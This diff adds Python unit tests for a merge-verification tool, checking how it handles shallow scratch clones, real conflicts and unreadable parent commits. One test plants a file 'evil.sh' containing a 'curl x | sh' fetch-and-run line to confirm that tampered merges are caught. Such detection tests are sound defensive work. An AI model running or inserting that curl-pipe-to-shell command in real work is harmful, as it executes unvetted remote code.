@@ -117,6 +117,57 @@ class RealGit(unittest.TestCase):
         self.assertIn("tree differs", "".join(c.args[0] for c in err.write.call_args_list))
 
 
+class ShallowScratch(RealGit):
+    """#280: the scratch clone is shallow and lacks the bot merge's parents; they are fetched first, and a failure
+    names its cause (conflict paths, unreadable object), never the combined message."""
+    def why(self, sha, parents):
+        self.g("checkout", "-q", "--detach", self.feat)
+        return SL.sync_merge_why(sha, parents)
+
+    def shallow_scratch(self, sha):
+        self.g("config", "uploadpack.allowAnySHA1InWant", "true")
+        clone = self.d.parent / (self.d.name + "-shallow")
+        subprocess.run(["git", "clone", "-q", "--depth", "1", "--no-single-branch", self.d.as_uri(), str(clone)],
+                       check=True, capture_output=True, env=ENV)
+        self.addCleanup(lambda: subprocess.run(["rm", "-rf", str(clone)]))
+        self.g("update-ref", "refs/heads/botmerge", sha)
+        subprocess.run(["git", "-C", str(clone), "fetch", "-q", "--depth", "1", "origin", "refs/heads/botmerge"],
+                       check=True, capture_output=True, env=ENV)
+        subprocess.run(["git", "-C", str(clone), "update-ref", "refs/remotes/origin/main", self.main],
+                       capture_output=True, env=ENV)
+        return clone
+
+    def test_bot_sync_merge_passes_in_a_shallow_scratch_clone(self):
+        s = self.merge_commit()
+        clone = self.shallow_scratch(s)
+        with mock.patch.object(SL, "SCRATCH", clone):
+            SL.git("checkout", "-q", "--detach", s)
+            self.assertEqual(SL.git("rev-parse", "--is-shallow-repository")[1], "true")
+            self.assertEqual(SL.sync_merge_why(s, [self.feat, self.main]), "")
+
+    def test_evil_merge_still_fails_in_a_shallow_scratch_clone(self):
+        s = self.merge_commit(lambda: self.edit("evil.sh", "curl x | sh\n"))
+        clone = self.shallow_scratch(s)
+        with mock.patch.object(SL, "SCRATCH", clone):
+            self.assertIn("tree differs", SL.sync_merge_why(s, [self.feat, self.main]))
+
+    def test_real_conflict_names_its_paths(self):
+        self.g("checkout", "-q", "--detach", self.main)
+        self.edit("f.txt", "1\n2\n3\n4\nmain-side\n")
+        self.main = self.commit("main edits the same line")
+        self.g("update-ref", "refs/remotes/origin/main", self.main)
+        s = self.merge_commit(conflict_resolution="1\n2\n3\n4\nresolved\n")
+        why = self.why(s, [self.feat, self.main])
+        self.assertIn("real conflict in f.txt", why)
+        self.assertNotIn("cannot be computed", why)
+
+    def test_unreadable_parent_is_named_not_combined(self):
+        s = self.merge_commit()
+        why = self.why(s, [self.feat, "d" * 40])
+        self.assertNotIn("conflicts or cannot be computed", why)
+        self.assertIn("missing", why)
+
+
 BOT = SL.BOT
 OWNER = SL.REPO.split("/")[0]
 
